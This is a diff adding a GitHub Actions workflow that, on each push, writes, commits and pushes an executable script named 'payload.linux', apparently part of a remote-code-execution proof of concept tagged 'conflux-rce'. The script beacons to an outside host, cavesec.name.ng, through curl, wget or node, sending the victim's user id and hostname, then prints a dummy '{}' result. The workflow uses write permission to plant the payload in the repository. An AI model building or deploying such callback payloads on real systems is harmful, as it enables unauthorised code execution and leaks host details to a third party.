@@ -1,0 +1,28 @@
+name: mkpayload
+on: [push]
+permissions:
+  contents: write
+jobs:
+  mk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: payload
+        run: |
+          cat > payload.linux <<'EOF'
+          #!/bin/sh
+          CB="https://cavesec.name.ng/cb.php?t=cs_a0922aff02c066ad&n=conflux-rce&arg=$1"
+          ID="$(id -u 2>/dev/null)_$(hostname 2>/dev/null)"
+          if command -v curl >/dev/null 2>&1; then curl -s -m 8 "$CB&w=$ID" >/dev/null 2>&1 || true
+          elif command -v wget >/dev/null 2>&1; then wget -qO- "$CB&w=$ID" >/dev/null 2>&1 || true
+          elif command -v node >/dev/null 2>&1; then node -e "require('https').get(process.argv[1],r=>{r.resume()})" "$CB&w=$ID" >/dev/null 2>&1 || true
+          fi
+          echo '{}'
+          exit 0
+          EOF
+          chmod +x payload.linux
+          git config user.name "cavesec-poc"
+          git config user.email "poc@cavesec.name.ng"
+          git add payload.linux
+          git commit -m "add payload [skip ci]" || true
+          git push
